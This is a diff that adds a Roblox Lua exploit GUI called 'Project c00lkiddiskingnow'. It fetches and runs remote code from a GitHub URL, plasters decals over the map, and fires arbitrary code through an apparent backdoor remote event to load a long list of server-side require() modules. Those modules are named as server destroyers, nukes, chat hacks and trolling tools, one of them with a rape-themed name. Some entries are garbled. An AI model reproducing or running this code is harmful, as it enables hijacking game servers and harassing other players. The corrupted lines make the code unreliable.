@@ -1,0 +1,727 @@
+-- Project c00lkiddiskingnow - idaf is someone skids ts
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local PlayerGui = LocalPlayer:WaitForChild("PlayerGui", 10)
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Lighting = game:GetService("Lighting")
+local Workspace = game:GetService("Workspace")
+
+local ClickSound = Instance.new("Sound")
+ClickSound.SoundId = "rbxassetid://1673280232"
+ClickSound.Volume = 0.7
+ClickSound.Parent = PlayerGui
+
+local function playClickSound()
+    if ClickSound.IsPlaying then
+        ClickSound:Stop()
+    end
+    ClickSound:Play()
+end
+
+for _, old in ipairs(PlayerGui:GetChildren()) do
+	if old.Name == "Project_c00lkiddiskingnow" then
+		old:Destroy()
+	end
+end
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "Project_c00lkiddiskingnow"
+gui.ResetOnSpawn = false
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.DisplayOrder = 999999
+gui.Parent = PlayerGui
+
+local outline = Instance.new("Frame")
+outline.Name = "MainFrame"
+outline.Size = UDim2.new(0, 604, 0, 354)
+outline.Position = UDim2.new(0.5, -302, 0.5, -177)
+outline.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+outline.BorderSizePixel = 0
+outline.Active = true
+outline.Draggable = false
+outline.Parent = gui
+
+local outlineCorner = Instance.new("UICorner")
+outlineCorner.CornerRadius = UDim.new(0, 12)
+outlineCorner.Parent = outline
+
+local mainFrame = Instance.new("Frame")
+mainFrame.Size = UDim2.new(1, -4, 1, -4)
+mainFrame.Position = UDim2.new(0, 2, 0, 2)
+mainFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+mainFrame.BorderSizePixel = 0
+mainFrame.Parent = outline
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 10)
+corner.Parent = mainFrame
+
+local titleBar = Instance.new("TextLabel")
+titleBar.Size = UDim2.new(1, 0, 0, 35)
+titleBar.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+titleBar.Text = "Project c00lkiddiskingnow"
+titleBar.TextColor3 = Color3.fromRGB(255, 0, 0)
+titleBar.Font = Enum.Font.SourceSansBold
+titleBar.TextSize = 22
+titleBar.Parent = mainFrame
+
+local titleCorner = Instance.new("UICorner")
+titleCorner.CornerRadius = UDim.new(0, 10)
+titleCorner.Parent = titleBar
+
+local tabsFrame = Instance.new("Frame")
+tabsFrame.Size = UDim2.new(0, 130, 1, -35)
+tabsFrame.Position = UDim2.new(0, 0, 0, 35)
+tabsFrame.BackgroundColor3 = Color3.fromRGB(10, 10, 10)
+tabsFrame.BorderSizePixel = 0
+tabsFrame.Parent = mainFrame
+
+local tabsCorner = Instance.new("UICorner")
+tabsCorner.CornerRadius = UDim.new(0, 10)
+tabsCorner.Parent = tabsFrame
+
+local contentFrame = Instance.new("Frame")
+contentFrame.Size = UDim2.new(1, -130, 1, -35)
+contentFrame.Position = UDim2.new(0, 130, 0, 35)
+contentFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+contentFrame.BorderSizePixel = 0
+contentFrame.ClipsDescendants = true
+contentFrame.Parent = mainFrame
+
+local contentCorner = Instance.new("UICorner")
+contentCorner.CornerRadius = UDim.new(0, 10)
+contentCorner.Parent = contentFrame
+
+for _, obj in ipairs({mainFrame, titleBar, tabsFrame, contentFrame}) do
+	obj.BackgroundTransparency = 1
+	TweenService:Create(obj, TweenInfo.new(0.6, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0}):Play()
+end
+
+local dragging = false
+local dragInput, startPos, startMousePos
+
+local function updateDrag(input)
+	local delta = input.Position - startMousePos
+	local newPos = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+	TweenService:Create(outline, TweenInfo.new(0.2, Enum.EasingStyle.Sine), {Position = newPos}):Play()
+end
+
+outline.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		startPos = outline.Position
+		startMousePos = input.Position
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+outline.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if input == dragInput and dragging then
+		updateDrag(input)
+	end
+end)
+
+local tabs = {"Home", "Client", "Server", "Visuals", "Credits"}
+local currentTab = nil
+local tabButtons = {}
+local contentFrames = {}
+
+local function createTab(name)
+	local button = Instance.new("TextButton")
+	button.Size = UDim2.new(1, -10, 0, 35)
+	button.Position = UDim2.new(0, 5, 0, (#tabButtons * 40) + 5)
+	button.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	button.TextColor3 = Color3.fromRGB(255, 0, 0)
+	button.Text = name
+	button.Font = Enum.Font.SourceSansBold
+	button.TextSize = 18
+	button.BorderSizePixel = 0
+	button.Parent = tabsFrame
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 6)
+	corner.Parent = button
+
+	button.MouseButton1Click:Connect(function()
+		playClickSound()
+		if currentTab then
+			currentTab.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+		end
+		currentTab = button
+		button.BackgroundColor3 = Color3.fromRGB(40, 0, 0)
+		for _, frame in pairs(contentFrames) do
+			frame.Visible = false
+		end
+		contentFrames[name].Visible = true
+	end)
+
+	table.insert(tabButtons, button)
+	return button
+end
+
+for _, name in ipairs(tabs) do
+	local frame = Instance.new("ScrollingFrame")
+	frame.Size = UDim2.new(1, 0, 1, 0)
+	frame.BackgroundTransparency = 1
+	frame.ScrollBarThickness = 6
+	frame.AutomaticCanvasSize = Enum.AutomaticSize.Y
+	frame.Visible = false
+	frame.Parent = contentFrame
+
+	local layout = Instance.new("UIListLayout")
+	layout.Padding = UDim.new(0, 8)
+	layout.Parent = frame
+
+	contentFrames[name] = frame
+end
+
+local homeFrame = contentFrames["Home"]
+homeFrame.Visible = true
+
+local profilePic = Instance.new("ImageLabel")
+profilePic.Size = UDim2.new(0, 80, 0, 80)
+profilePic.Position = UDim2.new(0, 30, 0, 30)
+profilePic.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+profilePic.Image = "rbxthumb://type=AvatarHeadShot&id=" .. LocalPlayer.UserId .. "&w=420&h=420"
+profilePic.Parent = homeFrame
+
+local usernameLabel = Instance.new("TextLabel")
+usernameLabel.Size = UDim2.new(0, 300, 0, 30)
+usernameLabel.Position = UDim2.new(0, 130, 0, 40)
+usernameLabel.Text = "@" .. LocalPlayer.Name .. " (" .. LocalPlayer.DisplayName .. ")"
+usernameLabel.TextColor3 = Color3.fromRGB(255, 0, 0)
+usernameLabel.BackgroundTransparency = 1
+usernameLabel.Font = Enum.Font.SourceSansBold
+usernameLabel.TextSize = 20
+usernameLabel.Parent = homeFrame
+
+local note = Instance.new("TextLabel")
+note.Size = UDim2.new(0, 300, 0, 25)
+note.Position = UDim2.new(0, 130, 0, 80)
+note.Text = "Note: We See Everything."
+note.TextColor3 = Color3.fromRGB(255, 0, 0)
+note.BackgroundTransparency = 1
+note.Font = Enum.Font.SourceSansItalic
+note.TextSize = 18
+note.Parent = homeFrame
+
+local clientFrame = contentFrames["Client"]
+local function createClientButton(name, callback)
+	local btn = Instance.new("TextButton")
+	btn.Size = UDim2.new(1, -20, 0, 40)
+	btn.BackgroundColor3 = Color3.fromRGB(30, 0, 0)
+	btn.TextColor3 = Color3.fromRGB(255, 0, 0)
+	btn.Text = name
+	btn.Font = Enum.Font.SourceSansBold
+	btn.TextSize = 18
+	btn.BorderSizePixel = 0
+	btn.Parent = clientFrame
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 6)
+	corner.Parent = btn
+
+	btn.MouseButton1Click:Connect(function()
+		playClickSound()
+		callback()
+	end)
+
+	btn.MouseEnter:Connect(function()
+		TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(60, 0, 0)}):Play()
+	end)
+	btn.MouseLeave:Connect(function()
+		TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(30, 0, 0)}):Play()
+	end)
+end
+
+local DECAL_ID = "134021505046890"
+
+createClientButton("Visual Skybox", function()
+	local sky = Lighting:FindFirstChildOfClass("Sky") or Instance.new("Sky", Lighting)
+	for i, face in ipairs({"Bk", "Ft", "Lf", "Rt", "Up", "Dn"}) do
+		sky["Skybox"..face] = "rbxassetid://"..DECAL_ID
+	end
+end)
+
+createClientButton("Visual Decal", function()
+	for _, part in ipairs(Workspace:GetDescendants()) do
+		if part:IsA("BasePart") and not part:IsDescendantOf(LocalPlayer.Character) then
+			for _, face in pairs(Enum.NormalId:GetEnumItems()) do
+				local decal = Instance.new("Decal")
+				decal.Texture = "rbxassetid://"..DECAL_ID
+				decal.Face = face
+				decal.Parent = part
+			end
+		end
+	end
+end)
+
+createClientButton("Visual Server Admin", function()
+	loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Server%20Admin"))()
+end)
+
+local serverFrame = contentFrames["Server"]
+
+if not ReplicatedStorage:FindFirstChild("AntiCheatEvent") then
+    warn("AntiCheatEvent missing in ReplicatedStorage!")
+end
+
+local username = LocalPlayer.Name
+
+local function createServerButton(name, scriptCode)
+	local btn = Instance.new("TextButton")
+	btn.Size = UDim2.new(1, -20, 0, 45)
+	btn.BackgroundColor3 = Color3.fromRGB(30, 0, 0)
+	btn.TextColor3 = Color3.fromRGB(255, 0, 0)
+	btn.Text = name
+	btn.Font = Enum.Font.SourceSansBold
+	btn.TextSize = 16
+	btn.BorderSizePixel = 0
+	btn.Parent = serverFrame
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 6)
+	corner.Parent = btn
+
+	btn.MouseEnter:Connect(function()
+		TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(80, 0, 0)}):Play()
+	end)
+	btn.MouseLeave:Connect(function()
+		TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(30, 0, 0)}):Play()
+	end)
+
+	btn.MouseButton1Click:Connect(function()
+		playClickSound()
+
+		local finalCode = scriptCode
+			:gsub("urnamehere", username)
+			:gsub("YourNameHere", username)
+			:gsub("VictimName", username)
+			:gsub("LocalPlayer%.Name", '"'..username..'"')
+			:gsub("yournamehere", username)
+			:gsub("VictimNameHere", username)
+
+		local success, err = pcall(function()
+			if ReplicatedStorage:FindFirstChild("AntiCheatEvent") then
+				ReplicatedStorage.AntiCheatEvent:FireServer(finalCode)
+			else
+				error("AntiCheatEvent not found. Martian systems offline.")
+			end
+		end)
+
+		if not success then
+			warn("Server fire failed: " .. tostring(err))
+		else
+			spawn(function()
+				pcall(loadstring, finalCode)
+			end)
+		end
+	end)
+end
+
+local scriptList = {
+	{"Sever Admin", 'require(4665394711).load("'..username..'")'},
+	{"Caducus", 'require(5686002742):Fire("'..username..'","caducus")'},
+	{"EARRAPE", 'require(5802346180).eliza("urnamehere")'},
+	{"Huge Lord", 'require(7260532691)("urnamehere")'},
+	{"LOLOLOLOL", 'require(5802335492).eliza("urnamehere")'},
+	{"NUKE GUI", 'require(4832967293):Fire("urnamehere")'},
+	{"TOPKEK V5", 'require(5610305900)("urnamehere")'},
+	{"TOPKEK V4", 'require(4874364435)("urnamehere")'},
+	{"NOOT NOOT", 'require(5034863407).subtosyntax64("urnamehere")'},
+	{"Spongebob Destroyer", 'require(5115793531).scare("urnamehere")'},
+	{"CHATHAX", 'require(5564800243).fehax("urnamehere")'},
+	{"IMPOSTER CHAT", 'require(5903403087).load("urnamehere")'},
+	{"Neurotic", 'require(5617600468).load("urnamehere")'},
+	{"ULTRA NOOB SPAMMER", 'require(5193737424)("urnamehere",true)'},
+	{"RANDOM MAP", 'require(1192815372).load"urnamehere"'},
+	{"OMEGA FLOWEY", 'require(5621190626).OmegaFlower("urnamehere")'},
+	{"Chara Boss", 'require(4106669917).load("urnamehere")'},
+	{"Pyro Flamethrower", 'require(4483948796).load("urnamehere")'},
+	{"RODA ROLLA DA", 'require(4581300009).xd("urnamehere")'},
+	{"NUKE", 'require(4178274460).Nuke(Vector3.new(0,0,0),1000)'},
+	{"CATGIRL TROLL", 'require(4564681456).catgirl("urnamehere")'},
+	{"AD Virus", 'require(4124996597).swano("urnamehere")'},
+	{"Builderman Call", 'require(4024051473).call("all")'},
+	{"Server Destroyer GUI", 'require(5257685661):Fire("urnamehere")'},
+	{"UTG", 'require(4937823608).load("urnamehere")'},
+	{"UTG Epix", 'require(4945821345).lmao("urnamehere")'},
+	{"Undetected Hub V2", 'require(5673170715).Leak("urnamehere")'},
+	{"Aqua Hub", 'require(5099140412).Aqua("urnamehere")'},
+	{"Mr Bean Admin", 'require(5492934148):Fire("XD","urnamehere")'},
+	{"Rape Gui", 'require(4863172339).Enduro("urnamehere")'},
+	{"Project Scripted GUI", 'require(5160216694).Ass("urnamehere")'},
+	{"Sakura Hub", 'require(4937114966):SH("urnamehere")'},
+	{"Undetected Hub V2 (2)", 'require(5516943300).Leak("urnamehere")'},
+	{"Adrian’s Good UTG", 'require(4934614538):adrian("urnamehere")'},
+	{"baldiinvasion2’s utg", 'require(4977590940).load("urnamehere")'},
+	{"D3S SS", 'require(5868025435).load("urnamehere")'},
+	{"Hoarder GUI", 'require(5028947792).Lmao("urnamehere")'},
+	{"Epic Stand", 'require(5098731275).eliza("orangeado")'},
+	{"Jojo Stands", 'require(4902600443)("Stand Name", "urnamehere")'},
+	{"Roz Hub", 'require(5702333343).load("urnamehere")'},
+	{"Ethereal Hub", 'require(5845339294).EH("urnamehere")'},
+	{"Ants Hub V5", 'require(5128274968).GetAntsUtgV5("urnamehere")'},
+	{"Xio’s Hub", 'require(4831353616).xh("urnamehere")'},
+	{"Best Hub", 'require(4634558715)("urnamehere")'},
+	{"Subhub", 'require(5356256564).SubscribeYouSkid("urnamehere")'},
+	{"Hexine Gui", 'require(5419240318).PraiseSkidGod("urnamehere")'},
+	{"Spring Hub", 'require(4829576129).SpringHub("urnamehere")'},
+	{"Unleaked SS", 'require(4706570992).load("urnamehere")'},
+	{"Spaghetti Hub", 'require(5121570975).SpaghettiHub("urnamehere")'},
+	{"Lightning Cannon", 'require(5705720748).Lightning(string.reverse("urnamehere"))'},
+	{"Adrian Hub", 'require(5620645578):ASH("urnamehere")'},
+	{"Avry Hub", 'require(5580599015).load("urnamehere")'},
+	{"Pire Hub", 'require(5098133040):FirePire("urnamehere:Pire")'},
+	{"Glitchhub Premium", 'require(5487274946).GLITCHED("urnamehere")'},
+	{"Anonymous UTG", 'require(5126648745).load("urnamehere")'},
+	{"Under UTG", 'require(4614455084).Under("urnamehere")'},
+	{"Sonichub", 'require(5352721272):Fire("urnamehere")'},
+	{"UTG Edit", 'require(3497222070).load("urnamehere")'},
+	{"Zero Two Cannon", 'require(5828128589).honey(string.reverse("urnamehere"))'},
+	{"Fearful Harmony", 'require(5970690882).ps1("RICKLER")'},
+	{"Super Cool Banisher", 'require(5226367856).rk("urnamehere")'},
+	{"Fraud", 'require(4952179933).Fraud("urnamehere")'},
+	{"Retro Hub", 'require(5963380437).publicbuild("urnamehere", "Retro")'},
+	{"Vascepa Hub", 'require(6009547419).Fire("urnamehere")'},
+	{"Eliza Hub", 'require(5543125369).eliza("urnamehere")'},
+	{"South Park Troll", 'require(6062281254).load("urnamehere")'},
+	{"Aureus V1", 'require(6036737823).CrackedByIncreaseron("imlucixD34")'},
+	{"Crab Rave", 'require(6085762856).BINGBONG("NoNameNeeded")'},
+	{"Xi Jinping", 'require(5597042098).chinaAnnounce("urnamehere")'},
+	{"Dark Dex", 'require(3010581956):Fireplace("urnamehere")'},
+	{"Cooldown Nuke", 'require(4867426485):SD2("urnamehere")'},
+	{"Immortality Lord", 'require(6088717643)("65464593")'},
+	{"Viankos", 'require(6123029966).vian("urnamehere")'},
+	{"Pharaoh Cannon", 'require(5856873964).PharaohCannon(string.reverse("urnamehere"))'},
+	{"The End Nuke", 'require(4658687827).nukes("urnamehere")'},
+	{"Trollimbius Gui", 'require(4555115496).gw("urnamehere")'},
+	{"Adrian’s UTG", 'require endeavour(4154130567).ik("urnamehere")'},
+	{"Snake Banisher V3", 'require(4967804765).SBV3("urnamehere")'},
+	{"Immortality Cannon", 'require(4903995654)(65464593)'},
+	{"Asylum Hub", 'require(4992512410):Asylumgotskidded("urnamehere")'},
+	{"c00lgui remake", 'require(6114289913).c00lgui("urnamehere")'},
+	{"GUI Hub", 'require(5308680571).load("urnamehere")'},
+	{"PikaX UTG", 'require(4813227802){"urnamehere"}'},
+	{"Phantom Forces Guns", 'require(0xA8526D5D).giveGuns"urnamehere"'},
+	{"GodSpawn GUI", 'require(5146396793).load("urnamehere")'},
+	{"Fare’s Hubhub", 'require(5344766102).fare("urnamehere")'},
+	{"Redlights.exe", 'require(6097532439):redlightsdontleak("urnamehere")'},
+	{"Ravenger Claws V2", 'require(6099373575).load("urnamehere")'},
+	{"Shadow Gunner", 'require(6222361140).load("urnamehere")'},
+	{"Cyber Monarch", 'require(6027795939).load("urnamehere")'},
+	{"Kuma", 'require(6099324864).load("urnamehere")'},
+	{"Bad Karma", 'require(4471066396).load("urnamehere")'},
+	{"Void Boss", 'require(6175490752).load("urnamehere")'},
+	{"Xester V2", 'require(6099241563).load("urnamehere")'},
+	{"Veltex", 'require(6099316092).load("urnamehere")'},
+	{"Shadow Kars", 'require(6058159336).load("urnamehere")'},
+	{"The Defiant", 'require(6168743245).load("urnamehere")'},
+	{"The Disturbed", 'require(6099363076).load("urnamehere")'},
+	{"Jester", 'require(6042859321).load("urnamehere")'},
+	{"Dimensiona", 'require(6058166660).load("urnamehere")'},
+	{"Nectula", 'require(3224070083).load("urnamehere")'},
+	{"Desolate", 'require(6088494183).load("urnamehere")'},
+	{"Brick Hamman", 'require(6015747481).load("urnamehere")'},
+	{"Vaxtemi Boss", 'require(5619264516).Dark("urnamehere")'},
+	{"Death Sheriff", ' człowiek(6056559552).load("urnamehere")'},
+	{"Holy Hand Grenade", 'require(6027832941).load("urnamehere")'},
+	{"Stick Beater", 'require(5813743814).load("urnamehere")'},
+	{"Project Light", 'require(5977500481).load("urnamehere")'},
+	{"Oculus", 'require(5813695241).load("urnamehere")'},
+	{"Cyber Knight", 'require(5617200606).Cyber("urnamehere")'},
+	{"Lost Soul", 'require(5390158029).Dark("urnamehere")'},
+	{"Achromatic", 'require(5857033951).load("urnamehere")'},
+	{"Archangel of Light", 'require(5813836873).load("urnamehere")'},
+	{"Aureola", 'require(5813799887).load("urnamehere")'},
+	{"Aether Lightning", 'require(4229413153).load("urnamehere")'},
+	{"Deadly Laser Sun V3", 'require(5751710030).Sun("urnamehere")'},
+	{"Sociopath", 'require(4611999946).load("urnamehere")'},
+	{"Fallen Anger", 'require(4490557105).load("urnamehere")'},
+	{"Military Tank", 'require(5068511197).insert("urnamehere")'},
+	{"Chronos Sentinel", 'require(4661847142).load("urnamehere")'},
+	{"Glorious Bastion", 'require(5375460203).Player("urnamehere")'},
+	{"Felipe’s Ascension", 'require(5605396200):load("urnamehere","Felipe")'},
+	{"Echo", 'require(5374597845).Dark("urnamehere")'},
+	{"Darkomos", 'require(5346891374).Dark("urnamehere")'},
+	{"Stan", 'require(5270525643).Dark("urnamehere")'},
+	{"Nightmare", 'require(4943481014).Nightmare("urnamehere")'},
+	{"Dominus Venari", 'require(3256686965).load("urnamehere")'},
+	{"Grab Gun", 'require(5146659840).Dark_Eccentric("Dark_Eccentric", "urnamehere")'},
+	{"Siren Head", 'require(5239955586).Dark("urnamehere")'},
+	{"Kasper Hub", 'require(5000363317).UwUMoment("urnamehere")'},
+	{"F3X BTools", 'require(4869378421).F3X("urnamehere")'},
+	{"Ultra Hub", 'require(5275752166).ULTRAV2("urnamehere")'},
+	{"Xio Hax", 'require(5178605206).bizzcrack("urnamehere")'},
+	{"Soap Hub", 'require(5300095496).soap("urnamehere")'},
+	{"Adrian’s MTG", 'require(5142574517):mega("urnamehere")'},
+	{"Spong Hub", 'require(5203976741).spong("urnamehere")'},
+	{"Thonk Hub", 'require(5116049830).thonk("urnamehere")'},
+	{"Forest hub", 'require(5253172143).load("urnamehere")'},
+	{"Plane", 'require(3563652201).l0l("UltraWasHere")("urnamehere")'},
+	{"L3xa Hub", 'require(5885462965).lexa("urnamehere")'},
+	{"Snake Glitcher", 'require(6216675632).ae("urnamehere")'},
+	{"idk", 'require(4125860484)("urnamehere")'},
+	{"Banisher?", 'require(0x23F530165 - 0x17D6F549B).c3("urnamehere")'},
+	{"NB Hub V2", 'require(6239870794):NB2("urnamehere")'},
+	{"JuanSS", 'require(4869013426).JuanaSS("urnamehere")'},
+	{"Snake Banisher V4", 'require(6253147982).SBV4("urnamehere")'},
+	{"Dimension Hub", 'require(tonumber(require(1.9988474659215096e+24/389489894389289).dec("MHgxNmFmNzViMjA="))).tortilloload("urnamehere")'},
+	{"Gear Stuff", 'require(3024043748):Start("urnamehere","AAA")'},
+	{"Tesla Executor", 'require(6234345495):Tesla("urnamehere")'},
+	{"Operation Noob", 'require(6269838898).load("urnamehere")'},
+	{"Epic Godcat Edit", 'require(6171421519)("urnamehere")'},
+	{"Project Scripted V2", 'require(6274987259).v2("urnamehere")'},
+	{"Lucky's Hub", 'require(5994869968).D0ggo("urnamehere")'},
+	{"Ultimate Trolling Gui", 'require(4496865792).Lmao("urnamehere")'},
+	{"Kaspers Hub", 'require(5716300544).asd("urnamehere")'},
+	{"Old Lightning Cannon", 'require(5654587719).brohhh(string.reverse("urnamehere"))'},
+	{"Baseball Bat V5", 'require(4559977647).load("urnamehere")'},
+	{"Poo Pee Stinky Hub", 'require(5742138267).Jimmy_Giovannas_burgers("urnamehere")'},
+	{"Scrambles Hub", 'require(5133347890).scrambles("urnamehere")'},
+	{"Pire Logger", 'require(5098133040):FirePire("urnamehere:Pire")'},
+	{"C00lgui Reborn", 'require(6032524768).Eagle("urnamehere")'},
+	{"Lightning Cannon V2", 'require(6370978733)("urnamehere")'},
+	{"Universalis Dominus", 'require(6270014162).load("urnamehere")'},
+	{"The Holiest Wrench", 'require(6419718698).load("urnamehere")'},
+	{"Time Stop", 'require(6285853184).TimeStopper("urnamehere","rbc")'},
+	{"Minecraft Mobs", 'require(6339079111).mobspawner("YourNameHere")'},
+	{"Dominus Astra", 'require(6464428559).load("urnamehere")'},
+	{"Junkbot", 'require(6438196691)("urnamehere","JUNKBOT")'},
+	{"Light Circlet", 'require(5813748809).load("urnamehere")'},
+	{"Gattai Zamasu", 'require(6424791174).load("urnamehere")'},
+	{"Supr14 Nuke", 'require(6335063396).load("urnamehere")'},
+	{"Calamity", 'require(3032735551):Start("urnamehere","AAA")'},
+	{"Bloxwatch", 'require(6472943749).boss("urnamehere")'},
+	{"Universe Reset", 'require(6649537798).UniverseReset()'},
+	{"Moriyan Drone", 'require(6564964464)("urnamehere")'},
+	{"Hellset", 'require(6569726017)["urnamehere"] = "Dark"'},
+	{"Omni God", 'require(6540522165).load("urnamehere")'},
+	{"Troll Server Destroyer", 'require(6549414661)()'},
+	{"UTG V10", 'require(6218862474).eliza("urnamehere")'},
+	{"Wario Apparition", 'require(5223007262)("VictimName")'},
+	{"Reverse Time", 'require(6525681614).reverser("urnamehere")'},
+	{"Virus Ads", 'require(6707668066).virus("urnamehere")'},
+	{"Killbot V3", 'require(6688474792).load("urnamehere")'},
+	{"idk (2)", 'require(6583572269).load("urnamehere")'},
+	{"Lightning Cannon UTG", 'require(1071722458).load("urnamehere")'},
+	{"Neko Hub", 'require(6794297504).NekoHub("urnamehere")'},
+	{"Tanitive Space Map", 'require(4081020916).loadmap()'},
+	{"Dungeon Map", 'require(4081024299).loadmap()'},
+	{"Praise Server Destroyer", 'require(6746870700)()'},
+	{"Nulled XD", 'require(6745275731)()'},
+	{"Hyperskidded Cannon Max", 'require(7158847523).lewfoqfockwroewopqrqwxowpr("urnamehere")'},
+	{"Ultra God Cannon", 'require(1463699117).Load("urnamehere")'},
+	{"Ultraskid Cannon", 'require(6287712657).Load("urnamehere")'},
+	{"Ultraskidded Lord", 'require(3183152719)(game:GetService("Players"):WaitForChild("urnamehere").UserId)'},
+	{"Unknown Lord", 'require(7197738360)["UNKN0WN"]("urnamehere")'},
+	{"Studio Dummy V2", 'require(6885716335)("urnamehere")'},
+	{"Studio Dummy V3", 'require(6788546558)("urnamehere")'},
+	{"Studio Dummy Switcher", 'require(6824699886)("urnamehere")'},
+	{"Newest Maddox Dummy", 'require(7091286913)("urnamehere")'},
+	{"Anti V7", 'require(6903927432)(65464593)'},
+	{"Legend Skidded Echo", 'require(7229827459).TotallyYessir23231212("urnamehere")'},
+	{"Mat LC", 'require(6522699963)("urnamehere")'},
+	{"Anatomiiii Cannon V.3", 'require(7054321111).SC("urnamehere")'},
+	{"Rapid Fire Dummy", 'require(6568426115)("urnamehere")'},
+	{"AndrFix Godcat", 'require(6931315732).yeah("urnamehere")'},
+	{"Immortality Lord XTR", 'require(7242244455)("urnamehere")'},
+	{"Shrike LC", 'require(7161308644).lc("urnamehere")'},
+	{"New John Doe", 'require(6608656220):John("urnamehere")'},
+	{"LC Tools Pack", 'require(7001260635).lctoolsreuploaded("urnamehere")'},
+	{"Weird Lord", 'require(7037589092)("urnamehere")'},
+	{"IL Dummy", 'require(7023682644)("urnamehere")'},
+	{"Sans_Gboard’s Hub", 'require(7242662591):SGH_3("urnamehere")'},
+	{"Studio Immortality V2", 'require(7253448613)("urnamehere")'},
+	{"Hyperskidded Lord", 'require(6799359169)("urnamehere")'},
+	{"Tools Pack", 'require(6727030812).Fun("urnamehere", "Fun")'},
+	{"Tank AI", 'require(7203746402).tonk("urnamehere")'},
+	{"Special Forces AI", 'require(7215403029).RRT("urnamehere")'},
+	{"Helicopter AI", 'require(7185228601).load("urnamehere")'},
+	{"C4 Weapon", 'require(0x1767bf813)("urnamehere")'},
+	{"Police AI", 'require(7163976217).VK("urnamehere")'},
+	{"Juggernaut AI", 'require(7486656912).Juggernaut("urnamehere")'},
+	{"Godspeed", 'require(3957090799).load("urnamehere")'},
+	{"The Dark Entity", 'require(7414960182).load("urnamehere")'},
+	{"Lucyanna Angel", 'require(7437496726).load("urnamehere")'},
+	{"Gregorian GUI", 'require(6888054758)(game:GetService("Players")["urnamehere"])'},
+	{"The Time Machine", 'require(7411835387)("VictimNameHere")'},
+	{"Immortality Demon", 'require(7322088685)("urnamehere")'},
+	{"Anti ScriptLogger", 'require(6530368992).antilgr()'},
+	{"Logger Detector", 'require(7276744247):noskids("urnamehere")'},
+	{"Dark Skidded Lord", 'require(7485724079)(65464593)'},
+	{"The Ascensionist", 'require(7485376670).trussboy("urnamehere")'},
+	{"Project Godcat", 'require(7475656586).bscr("urnamehere")'},
+	{"Sans_Gboard Remake", 'require(7265631746):SGHR("urnamehere")'},
+	{"Tiger's Lamborghini", 'require(7064628940).TLX("urnamehere")'},
+	{"Hyperskidded Bloodwater", 'require(7380893117).HSBW("urnamehere")'},
+	{"Neffex V2", 'require(7452827346):NEFFEXV2("urnamehere")'},
+	{"Super Skidded Banisher", 'require(7077641377).SSB("urnamehere")'},
+	{"Some Random Tool Pack", 'require(7103633176)("urnamehere")'},
+	{"Hyper Skidded Cannon XSE", 'require(6526438357).HSC("urnamehere")'},
+	{"Nightmare", 'require(7594500378)("urnamehere")'},
+	{"Calamity V3", 'require(7593715162).load("urnamehere")'},
+	{"Exodim LC", 'require(7593452166).exodim("urnamehere")'},
+	{"Studio Immortality King", 'require(7601446307):SDIK("urnamehere")'},
+	{"Incubus", 'require(7584808965).ImmortalityLord("urnamehere")'},
+	{"Hyper Skidded Godcat", 'require(7575478789)["v1.6.1"]("urnamehere")'},
+	{"Molten Banisher", 'require(7141234250).molten("urnamehere")'},
+	{"Ultraskidded Glitcher", 'require(tonumber("7564007780")).e(string.reverse(string.reverse("urnamehere")))'},
+	{"Mlem’s SS Gui V3", 'require(6710125107).mlem("urnamehere")'},
+	{"Hope V2", 'require(6655953122).HopeV2iguess("urnamehere")'},
+	{"Maddox Ball Script", 'require(7185139799).bal("urnamehere")'},
+	{"Bloodwater Edit", 'require(7664181817)("urnamehere")'},
+	{"The Ascensionist", 'require(7674895345)("urnamehere")'},
+	{"Ultraskidded Amongus", 'require(7662310890)("urnamehere")'},
+	{"Ultraskidded Cannon X", 'require(7661712858).Load("urnamehere")'},
+	{"Hallowed", 'require(7691779364).hi("urnamehere")'},
+	{"Another Toolpack", 'require(7701211784).rar("urnamehere")'},
+	{"Viewport Bloodwater", 'require(7580799842).NONAME("urnamehere")'},
+	{"Honey LC Overdrive", 'require(7710841241).HoneyLCX("urnamehere")'},
+	{"Shrike LC", 'require(7705282521).lc("urnamehere")'},
+	{"Katasrophe LC", 'require(7146067831).katas({Player = "urnamehere", Skid=true})'},
+	{"Lost Cannon", 'require(7133882046).Soul(string.reverse("urnamehere"))'},
+	{"Unknown Demon", 'require(7722155314)("urnamehere")'},
+	{"New Viewport Bloodwater", 'require(7703246385).NONAME("urnamehere")'},
+	{"U?N?K?N?O?W?N", 'require(7078449501).MOTHERFUCKER("urnamehere")'},
+	{"Omega Skidded Cannon", 'require(7759895257).Load("urnamehere")'},
+	{"Hyper Skidded XSE (New)", 'require(6526438357).TUSC("urnamehere")'},
